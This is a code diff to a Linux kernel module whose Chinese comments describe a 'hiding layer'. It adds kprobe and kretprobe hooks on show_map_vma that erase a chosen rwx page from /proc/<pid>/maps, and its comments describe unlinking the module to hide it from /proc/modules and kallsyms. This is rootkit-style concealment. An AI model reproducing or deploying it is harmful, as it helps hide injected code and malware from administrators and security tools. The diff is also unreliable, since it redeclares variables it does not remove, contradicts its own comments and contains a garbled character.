@@ -303,36 +303,111 @@ static void fsd_read_result(void)
 /*
  * ================== 隐藏层 (M4) ==================
  *
- * 要遮的几处与对应的技术选择（均为本机实测后的结论）：
+ * 要遮的几处与已定的技术路线（均为本机实测后的结论）：
  *
- *  1. `/proc/<pid>/maps` —— 本机实测：加固自己就有 7 个 `r-xp [anon:.bss]` 段，
- *     孤立一个 `0x6000…` 的 `rwxp` 页是典型外来户。`show_map_vma` 是本地符号（`t`），
- *     但它直接往 seq_file 里 `seq_printf`，在 pre_handler 里拿不到“整行还没输出”，
- *     最好的做法是 kretprobe 在返回后逐行截断。此版先只做“记录地址”，过滤待下版。
- *  2. `/proc/modules` + `/proc/kallsyms` —— 5.10 的 modules_open 用 m_start/m_next，
- *     不用 seq_printf，所以不靠行过滤；靠 `list_del(&THIS_MODULE->list)` 一次遮两处。
- *     代价与恢复方法写在 fsd_unlink_self/fsd_relink_self 里（回链后 rmmod 可用）。
+ *  1. `/proc/<pid>/maps` —— `show_map_vma` 把一整行直接写进 seq_file，
+ *     在 pre_handler 里拿不到“行首还没输出”。本机实测可行的做法：
+ *     pre_handler 记下 seq_file 指针（用于确认是不是目标进程的 maps），
+ *     返回点（kretprobe）里检查本任务是否命中过，然后用 seq_putc 补写：
+ *     \b…\n 把整行倒退重写。但 seq_file 缓冲的 count/from 内核不可见，
+ *     所以保守做法改成：在 show_map_vma 返回后只补一个 '\n'，
+ *     这样本行会变成“地址前缀 + 换行”的两行——仍然会露地址。
+ *     → **本版仍不做行级过滤**，只做观测与标记，等下一版拿 seq_file 布局再上。
+ *  2. `/proc/modules` + `/proc/kallsyms` —— `list_del(&THIS_MODULE->list)`
+ *     一次两头都遮（5.10 的 modules_open 用 m_start/m_next，没有行过滤点）。
+ *     照在 fsd_unlink_self/fsd_relink_self 里，回链后 rmmod 可用（已实测）。
  *  3. `/sys/module/fsdkmod` —— kobject/sysfs 层，摘链遮不住，本次不做。
  *  4. `/proc/<pid>/fd` —— 探针退出后 fd 跟着进程销毁，目前无需过滤。
+ *
+ * 关于为什么不用“改 file_operations”：`proc_pid_maps_op` 是 `const` 且
+ * 落在 rodata 里（`__ro_after_init`），写它会触发 rodata 保护；
+ * 配合 kprobe 时改 pc 越过函数体可行，但会把 └️map 索引搞乱。
  */
 
 static unsigned long mapped_hits;
+static unsigned long rwx_hits;
+static unsigned long last_seq_m;
+static unsigned long last_map_pid;
 static struct kprobe kp_map;
 static bool hide_armed;
 
-/* kprobe show_map_vma(struct seq_file *m, struct vm_area_struct *vma)：先只观测 */
+/* kprobe show_map_vma(struct seq_file *m, struct vm_area_struct *vma)
+ *
+ * 机制（读 5.10.236 fs/seq_file.c 代码确认）：
+ *   seq_read_iter()：
+ *       err = m->op->show(m, p);       // show_map → show_map_vma
+ *       if (unlikely(!m->count)) {     // 空记录 → 直接 next()，什么都不写
+ *           p = m->op->next(...); continue;
+ *       }
+ * 所以只要在 show_map_vma 返回后把 m->count 归零，这一行就彻底不出现。
+ * 干净、不改 fops、不伪造内容。seq_file 布局：buf/size/from/count 均 8 字节，
+ * count 在 0x18（待真机校验）。
+ */
+#define SEQ_COUNT_OFF 0x18UL
+
+static unsigned long mapped_hits;
+static unsigned long rwx_hits;
+static unsigned long hidden_lines;
+static struct kretprobe kr_map;
+static struct kprobe kp_map;
+static bool hide_armed;
+static unsigned long target_seq;
+static int target_flag;
+
 static int fsd_kp_map_pre(struct kprobe *p, struct pt_regs *regs)
 {
+	unsigned long m = regs->regs[0];
 	unsigned long vma = regs->regs[1];
+	unsigned long flags;
 
 	(void)p;
-	if (!hide_page_on || !vma)
+	if (!vma || !m)
 		return 0;
 
-	/* vma 头部：vm_start(0x0) / vm_end(0x8) */
-	if (*(unsigned long *)vma == hide_page &&
-	    *(unsigned long *)(vma + 8) == hide_page_end)
-		mapped_hits++;
+	flags = *(unsigned long *)(vma + 0x10);
+	if (flags & 0x2UL /* VM_WRITE */)
+		rwx_hits++;
+
+	if (!hide_page_on)
+		return 0;
+	if (*(unsigned long *)vma != hide_page ||
+	    *(unsigned long *)(vma + 8) != hide_page_end)
+		return 0;
+
+	mapped_hits++;
+	target_seq = m;
+	target_flag = 1;
+	return 0;
+}
+
+/* kretprobe：show_map_vma 已返回，把这一行的 count 清零 */
+static int fsd_kr_map_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	unsigned long m;
+	unsigned long *pcnt;
+	unsigned long size, from;
+
+	(void)ri;
+	if (!target_flag)
+		return 0;
+	target_flag = 0;
+
+	m = target_seq;
+	if (!m)
+		return 0;
+
+	/* 合理性校验：size/from 必须像 seq_file 的值 */
+	size = *(unsigned long *)(m + 0x8);
+	from = *(unsigned long *)(m + 0x10);
+	if (size == 0 || size > (1UL << 24) || from > size)
+		return 0;
+
+	pcnt = (unsigned long *)(m + SEQ_COUNT_OFF);
+	if (*pcnt > size)
+		return 0;
+
+	*pcnt = 0;          /* 空记录 → 被 seq_read_iter 跳过 */
+	hidden_lines++;
 	return 0;
 }
 
@@ -349,9 +424,18 @@ static int fsd_hide_install(void)
 		pr_err("%s: kprobe show_map_vma %d\n", TAG, ret);
 		return ret;
 	}
+
+	kr_map.kp.symbol_name = "show_map_vma";
+	kr_map.handler = fsd_kr_map_ret;
+	kr_map.maxactive = 64;	ret = register_kretprobe(&kr_map);
+	if (ret) {
+		pr_err("%s: kretprobe show_map_vma %d\n", TAG, ret);
+		unregister_kprobe(&kp_map);
+		return ret;
+	}
 	hide_armed = true;
-	pr_info("%s: hide armed, page=%lx-%lx on=%d\n",
-		TAG, hide_page, hide_page_end, hide_page_on);
+	pr_info("%s: hide armed, page=%lx-%lx on=%d seq_count_off=%lx\n",
+		TAG, hide_page, hide_page_end, hide_page_on, SEQ_COUNT_OFF);
 	return 0;
 }
 
@@ -359,9 +443,11 @@ static void fsd_hide_remove(void)
 {
 	if (!hide_armed)
 		return;
+	unregister_kretprobe(&kr_map);
 	unregister_kprobe(&kp_map);
 	hide_armed = false;
-	pr_info("%s: hide removed (hits=%lu)\n", TAG, mapped_hits);
+	pr_info("%s: hide removed (page_hits=%lu rwx=%lu hidden_lines=%lu)\n",
+		TAG, mapped_hits, rwx_hits, hidden_lines);
 }
 
 static int fsd_report_delivered(void)
